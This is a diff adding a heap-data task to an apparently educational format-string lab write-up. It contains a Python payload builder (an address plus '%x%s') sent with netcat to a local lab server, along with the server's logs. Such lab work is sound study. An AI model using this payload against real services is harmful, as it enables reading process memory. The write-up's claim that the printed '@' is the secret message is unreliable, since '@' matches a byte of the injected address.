@@ -159,3 +159,58 @@ The main vulnerability of the server program is that it accepts a format string 
 This attack is not limited to cases where the string is allocated on the stack. Format string vulnerabilities occur because user-controlled input is interpreted as a format string by functions like `printf`, regardless of whether the string resides in the stack or the heap. Specifiers such as "`%.8x`" can read arbitrary memory locations, and `%n` can write to them. However, exploiting the vulnerability is often easier when the string is on the stack, since the stack contains function arguments, local variables, and return addresses that are more predictable and accessible. When the string is allocated on the heap, the attack remains possible, but targeting specific memory locations may be more difficult because of the heap's less predictable structure and distance from critical control data.
 
 ### Task 2.B - Heap Data
+
+When running the server, we can see the address of the secret message (`0x080b4008`):
+
+```bash
+server-10.9.0.5 | Got a connection from 10.9.0.1
+server-10.9.0.5 | Starting format
+server-10.9.0.5 | The input buffer's address:    0xffffd5c0
+server-10.9.0.5 | The secret message's address:  0x080b4008
+server-10.9.0.5 | The target variable's address: 0x080e5068
+server-10.9.0.5 | Waiting for user input ......
+```
+
+`build_string.py`:
+
+```py
+import sys
+N = 1500
+content = bytearray(0x0 for i in range(N))
+
+number  = 0x080b4008 # the address of the secret message
+content[0:4]  =  (number).to_bytes(4,byteorder='little')
+s = "%x" + "%s" # here we use the s format string to read from the process's memory
+fmt  = (s).encode('latin-1')
+content[8:8+len(fmt)] = fmt
+
+with open('badfile', 'wb') as f:
+  f.write(content)
+```
+
+Client side:
+
+```bash
+[11/05/25]seed@VM:~/.../attack-code$ vim build_string.py
+[11/05/25]seed@VM:~/.../attack-code$ python3 build_string.py
+[11/05/25]seed@VM:~/.../attack-code$ cat badfile | nc 10.9.0.5 9090
+```
+
+Server side:
+
+```bash
+server-10.9.0.5 | Got a connection from 10.9.0.1
+server-10.9.0.5 | Starting format
+server-10.9.0.5 | The input buffer's address:    0xffffd1f0
+server-10.9.0.5 | The secret message's address:  0x080b4008
+server-10.9.0.5 | The target variable's address: 0x080e5068
+server-10.9.0.5 | Waiting for user input ......
+server-10.9.0.5 | Received 1500 bytes.
+server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffffd118
+server-10.9.0.5 | The target variable's value (before): 0x11223344
+server-10.9.0.5 |@
+                 The target variable's value (after):  0x11223344
+server-10.9.0.5 | (^_^)(^_^)  Returned properly (^_^)(^_^)
+```
+
+Here we can see the secret message ("`@`") being printed by the server.
